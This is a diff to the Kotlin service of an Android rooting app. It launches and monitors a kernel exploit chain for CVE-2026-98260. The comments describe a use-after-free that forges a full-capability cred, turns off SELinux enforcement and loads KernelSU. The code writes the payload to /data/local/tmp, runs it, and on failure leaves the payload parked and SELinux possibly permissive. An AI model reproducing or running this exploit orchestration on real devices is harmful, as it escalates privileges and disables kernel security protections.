@@ -13,14 +13,22 @@ import java.util.concurrent.atomic.AtomicBoolean
 /**
  * 临时 Root 的 Shizuku UserService（shell uid 进程）。
  *
- * 2026-11-29 用户指令「源码复制过来」：98260(zerocred) 与 99491(Aoki) 两条链的函数体
+ * 2026-11-29 用户指令「源码复制过来」：98260 与 99491(Aoki) 两条链的函数体
  * 逐字来自上游 `dada-cve-AN00` 的
  * `app/app/src/main/kotlin/com/ghostlock/app/shizuku/GhostlockUserService.kt`（HEAD b41d40c），
  * 只做三处本地化：包名、资产前缀加 `ghostlock/`（本仓资产都在 assets/ghostlock/）、
  * 去掉未移植后端的入口。其余后端（43499/89633/99233/98499/98937/99163）按用户指令不要。
  *
+ * 2026-12-03 修复：98260 从上游的 `zerocred` 契约改回 `fake`。构建时现编的是
+ * `app/third_party/cve-2026-98260/cve-2026-98260-uid0.c`，它只认 shell/daemon/caps/fake，
+ * 不读 CVE98260_ZEROCRED_*，成功标记是 ROOT_SHELL_OK 而不是 ZEROCRED_OK；旧契约下每次
+ * 运行都落 EXIT_NO_MATCH（假阴性），而 cred+8 的 uid/gid 零写其实已经打中（见
+ * /data/local/tmp/ghostlock-app/cve98260 的实机日志）。资产名沿用 zerocred 不改，二进制
+ * 仍是同一份 uid0.c，`fake` 是它自带模式，不需要 64560 的 su。
+ *
  * 内核适配面：两条链的内核相关数据全在资产里，不在代码里 ——
- * 98260：`cve98260/cve-2026-98260-zerocred`；99491：`cve99491-aoki/cve-2026-99491-exp`
+ * 98260：`cve98260/cve-2026-98260-zerocred`（由 `cve-2026-98260-uid0.c` 现编，文件名
+ * 沿用旧资产名，运行时走 `fake` 模式）；99491：`cve99491-aoki/cve-2026-99491-exp`
  * （载荷）、`cve99491-aoki/profile`（slide 可省略，省略时用 98499 leak 现取）、
  * `cve99491-aoki/syms.txt`（ko 符号表）；98499 leak 本体 `cve98499/cve-2026-98499-poc`。
  * 换内核 = 换这几份资产，不需要改本文件。
@@ -37,8 +45,11 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         /** 非零但可重试：没命中，设备完好。 */
         const val EXIT_NO_MATCH = 2
 
-        /** 98260 载荷 argv[1]：原地清 cred 的验证式 root。 */
-        const val ModeZerocred = "zerocred"
+        /** 98260 载荷 argv[1]：YuKongA 的 fake cred + ksud late-load 链。 */
+        const val ModeFake = "fake"
+
+        /** fake 链等 ksud late-load 的上限；KSU 模块一进 /proc/modules 就算成功。 */
+        const val CVE98260_KSU_WAIT_MS = 900_000L
 
         /* 98499 slide 提供者：载荷自己重试 8 次新的 uhid 设备（每次约 15s）；
          * service 侧对单次调用与整体取 slide 都设上限，避免卡死的 uhid 挂住后端。 */
@@ -81,9 +92,9 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
                 val workDir = File("/data/local/tmp/ghostlock-app/cve98260").apply {
                     require(isDirectory || mkdirs()) { "cannot create $absolutePath" }
                 }
-                val payloadFile = writePayload(workDir, "cve-2026-98260-zerocred", payload)
-                callback.onLog("<s> payload: ${payloadFile.absolutePath} (${payload.size}B, mode=zerocred)")
-                runCve98260Zerocred(payloadFile, workDir, null, callback, statusCallback)
+                val payloadFile = writePayload(workDir, "cve-2026-98260-uid0", payload)
+                callback.onLog("<s> payload: ${payloadFile.absolutePath} (${payload.size}B, mode=fake)")
+                runCve98260Fake(payloadFile, workDir, null, callback, statusCallback)
             }.getOrElse { error ->
                 runCatching { callback.onLog("<s> error: ${error.message}") }
                 1
@@ -93,12 +104,7 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         }, "ghostlock-cve98260-runner").start()
     }
 
-    /**
-     * CVE-2026-98260 Android port. The only escalation mode is `zerocred`:
-     * zero the live cred in place, prove uid 0 from a probe shell and exit 0
-     * (no legacy cred page, no module load, no park). `check` is a read-only
-     * readiness probe and stays reachable when the caller passes it.
-     */
+    /** 与 runCve98260 配对：App 侧先把载荷分块写进来，runCve98260 再整体取走。 */
     override fun beginCve98260() {
         synchronized(payloadLock) { pendingPayload.reset() }
     }
@@ -107,15 +113,15 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         synchronized(payloadLock) { pendingPayload.write(chunk) }
     }
 
-    /** Default CVE-2026-98260 path: zero the live cred in place (no legacy cred page,
-     * no module load, no reboot), then let the payload exec a probe shell as
-     * uid 0. Success is process exit 0 PLUS a verified marker: `ZEROCRED_OK`
-     * or the payload's `verified: uid 0 with non-empty caps after exec` line.
-     * A bare `probe worker uid=0` line is never enough: the worker also reports
-     * uid 0 when SECURE_NOROOT left CapEff empty. The log is kept on failure.
-     * The status is recorded on the existing `root` step so a panic mid-run
-     * leaves it in_progress for the next launch. No `/proc/modules` polling. */
-    private fun runCve98260Zerocred(
+    /** CVE-2026-98260 的 fake 链（YuKongA）：UAF 把 task->cred 换成构造好的全 caps
+     * fake cred、清掉 selinux_state.enforcing，再交 ksud late-load 把 KernelSU 拉进
+     * 本次开机。判据只有一条：/proc/modules 出现 `kernelsu `（模块活了才算 root）。
+     *
+     * 载荷里 `fake` 与 `zerocred` 的区别不是措辞：uid0.c 的默认分支只做一次 8 字节零写
+     * （cred+8 = uid+gid），securebits/SELinux/KSU 全都不碰，探针打完就退；fake 分支才
+     * 是完整的提权链。失败/超时下故意不 kill 载荷：它要 park 住 held zombie 维持 fake
+     * 页，杀掉会让 init 收尸后把零写落进已释放内存。 */
+    private fun runCve98260Fake(
         payloadFile: File,
         workDir: File,
         debugDir: String?,
@@ -123,69 +129,69 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         statusCallback: IGhostlockStatusCallback,
     ): Int {
         if (!debugDir.isNullOrEmpty()) callback.onLog("<s> debug dir: $debugDir")
-        val logFile = File(workDir, "cve-2026-98260-zerocred.log")
+        val logFile = File(workDir, "cve-2026-98260.log")
         prepareLogFile(logFile)
         statusCallback.onStatus("root", "in_progress")
-        /* The cred-only route never touches SELinux today, but the payload is
-         * the only component that could: snapshot it and restore defensively,
-         * exactly like the Aoki path. */
+        if (isKernelSuLive()) {
+            callback.onLog("<s> KernelSU is already live from this boot")
+            statusCallback.onStatus("root", "completed")
+            launchKernelSuManager(null, callback)
+            return 0
+        }
+        /* 98260 会把 root 交给 App 选中的 manager；这条 AIDL 已不带选择参数，所以
+         * 服务侧自己解析一次。解析不到就让载荷自发现（它总是优先 KernelSU）。 */
+        val resolved = runCatching {
+            ManagerScanner.resolveKsud(
+                context.packageManager,
+                null,
+                File("/data/local/tmp/ghostlock-app/ksud"),
+            )
+        }.getOrNull()
+        if (resolved != null) {
+            callback.onLog("<s> ksud resolved: ${resolved.file.absolutePath} (manager=${resolved.packageName})")
+        } else {
+            callback.onLog("<s> no manager with libksud.so; payload will self-discover")
+        }
+        /* fake 链会翻全局 selinux enforcing；KSU 没起来就回滚，别把设备留在 permissive。 */
         val enforceBefore = readSelinuxEnforcing()
-        callback.onLog(
-            "<b> CVE-2026-98260 zerocred: in-place cred zero write (no legacy cred page); " +
-                "slots=min exec=sh (probe)",
-        )
-        val process = ProcessBuilder(payloadFile.absolutePath, ModeZerocred)
+        callback.onLog("<b> CVE-2026-98260 fake cred -> ksud late-load (single boot, no reboot)")
+        val process = ProcessBuilder(payloadFile.absolutePath, ModeFake)
             .directory(workDir)
             .redirectErrorStream(true)
-            /* The mode-0 probe shell is non-interactive (`sh -c ...`); /dev/null
-             * stdin also keeps a payload that falls back to the interactive
-             * `sh -i` branch from parking on this service's inherited stdin
-             * pipe, which made every run hit the 180 s timeout with a live
-             * child left behind. */
+            /* fake 链不 exec 交互 shell，但 stdin 指向 /dev/null 可避免任何分支继承
+             * service 的管道后在 read 上停住。 */
             .redirectInput(ProcessBuilder.Redirect.from(File("/dev/null")))
             .redirectOutput(ProcessBuilder.Redirect.to(logFile))
             .apply {
-                /* min = uid/gid + securebits slots only; sh = payload mode 0:
-                 * exec a `sh -c` probe that prints ZEROCRED_OK and exits.
-                 * "shell" execs `sh -i`, whose stdin wait hangs the payload. */
-                environment()["CVE98260_ZEROCRED_SLOTS"] = "min"
-                environment()["CVE98260_ZEROCRED_EXEC"] = "sh"
+                if (resolved != null) {
+                    environment()["GHOSTLOCK_KSUD"] = resolved.file.absolutePath
+                    environment()["GHOSTLOCK_KSU_PKG"] = resolved.packageName
+                }
             }
             .start()
         val reader = Thread({
             tailSimpleLog(logFile, process, callback)
-        }, "ghostlock-cve98260-zerocred-log").apply {
+        }, "ghostlock-cve98260-log").apply {
             isDaemon = true
             start()
         }
         var rooted = false
         try {
-            if (!process.waitFor(180, TimeUnit.SECONDS)) {
-                callback.onLog(
-                    "<s> CVE-2026-98260 zerocred timed out after 180s; killed payload " +
-                        "process tree (log: ${logFile.absolutePath})",
-                )
-                return EXIT_NO_MATCH
+            val deadline = System.currentTimeMillis() + CVE98260_KSU_WAIT_MS
+            while (System.currentTimeMillis() < deadline) {
+                if (isKernelSuLive()) {
+                    rooted = true
+                    break
+                }
+                /* 载荷自己退出且 KSU 没起来 = 这次已经失败，不必等满 15 分钟。 */
+                if (!process.isAlive) break
+                Thread.sleep(1_000)
             }
-            runCatching { reader.join(2_000) }
-            val exit = process.exitValue()
-            val text = runCatching { logFile.readText() }.getOrDefault("")
-            /* Both markers are written only after the payload read the exec'd
-             * probe shell's own /proc/self/status (uid 0 and non-empty
-             * CapEff/CapPrm), and the payload exits 0 only on that path: the
-             * caps-empty path prints no marker and exits 1. Matching the bare
-             * `probe worker uid=0` line would accept the false positive. */
-            val zerocredOk = text.contains("ZEROCRED_OK")
-            val verified = zerocredOk ||
-                Regex("verified: uid 0 with non-empty caps after exec").containsMatchIn(text)
-            rooted = exit == 0 && verified
+            if (!rooted && isKernelSuLive()) rooted = true
             callback.onLog(
-                if (rooted) {
-                    "<b> ROOT_SUCCESS backend=cve_2026_98260+zerocred (no module load)"
-                } else {
-                    "<s> CVE-2026-98260 zerocred: no root (exit=$exit ZEROCRED_OK=$zerocredOk); " +
-                        "log kept at ${logFile.absolutePath}"
-                },
+                if (rooted) "<b> ROOT_SUCCESS backend=cve_2026_98260+kernelsu"
+                else "<s> CVE-2026-98260: KernelSU did not come up; device was not rebooted " +
+                    "(log: ${logFile.absolutePath})",
             )
             if (rooted) launchKernelSuManager(null, callback)
             return if (rooted) 0 else EXIT_NO_MATCH
@@ -193,17 +199,25 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
             runCatching { callback.onLog("<s> error: ${error.message}") }
             return 1
         } finally {
-            /* The 180 s branch kills while the payload is still alive; this
-             * covers an interrupt/exception too. On the normal exec=sh path the
-             * payload reaps its probe child before exiting, so nothing outlives
-             * it: a child left by a payload that exits 0 is reparented to init
-             * and can no longer be reached from this service. */
-            runCatching { if (process.isAlive) killProcessTree(process) }
             runCatching { reader.interrupt() }
-            runCatching { restoreSelinuxEnforcing(enforceBefore, callback) }
+            if (!rooted) {
+                if (process.isAlive) {
+                    /* 载荷还 park 着：late-load 可能仍在路上，此时回滚 enforcing 反而会把它打断。 */
+                    callback.onLog(
+                        "<s> CVE-2026-98260 payload still parked; leaving selinux enforcing to it",
+                    )
+                } else {
+                    runCatching { restoreSelinuxEnforcing(enforceBefore, callback) }
+                }
+            }
             runCatching { statusCallback.onStatus("root", if (rooted) "completed" else "failed") }
         }
     }
+
+    /** True once the late-loaded KernelSU module is listed by the kernel. */
+    private fun isKernelSuLive(): Boolean = runCatching {
+        File("/proc/modules").readLines().any { it.startsWith("kernelsu ") }
+    }.getOrDefault(false)
 
     /**
      * Runs the stable 98499 slide provider (the payload retries 8 fresh uhid
